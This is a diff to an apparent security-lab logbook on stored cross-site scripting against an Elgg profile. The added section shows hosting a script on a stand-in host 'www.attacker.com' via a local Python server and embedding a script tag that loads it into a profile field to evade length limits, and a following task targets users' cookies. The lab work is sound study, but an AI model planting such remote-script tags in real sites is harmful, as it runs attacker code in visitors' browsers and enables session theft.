@@ -44,6 +44,40 @@ _Figure 2: Browser alert displaying the injected message_
 
 **Conclusion:** As we can see, the alert is shown on the user screen with the provided message `XSS`. We can manipulate the alert to show any message or even use different scripts causing more damage.
 
+**Note on Using an External Script File:**
+
+For longer JavaScript payloads exceeding the profile field's character limit, use an external script.
+
+**Steps:**
+
+1. Create a directory and malicious script file:
+
+   ```sh
+   mkdir ~/attacker
+   cd ~/attacker
+   echo 'alert("XSS external payload");' > script.js
+   ```
+
+2. Emulate hosting on a real server by adding to `/etc/hosts`:
+
+   Add `127.0.0.1 www.attacker.com` to `/etc/hosts` (assuming a local server runs on port 8080).
+
+3. Start a local HTTP server to serve the script:
+
+   ```sh
+   python3 -m http.server 8080
+   ```
+
+   This command starts a simple HTTP server on port 8080, emulating hosting the malicious script on a real web server. The server will serve the `script.js` file when requested via HTTP.
+
+**Why correct:** Bypasses length restrictions while achieving the same XSS effect.
+
+**Thought Process:** Embed `<script type="text/javascript" src="http://www.attacker.com:8080/script.js"></script>` in the brief description.
+
+**Results:** Visitors see the alert, as with inline code.
+
+![External script alert](/docs/images/logbook7/external_alert.jpg)
+
 ### Task 2: Posting a Malicious Message to Display Cookies
 
 **Objective:** embed a JavaScript program in our Elgg profile, such that when another user views our profile, the user's cookies will be displayed in the alert window.
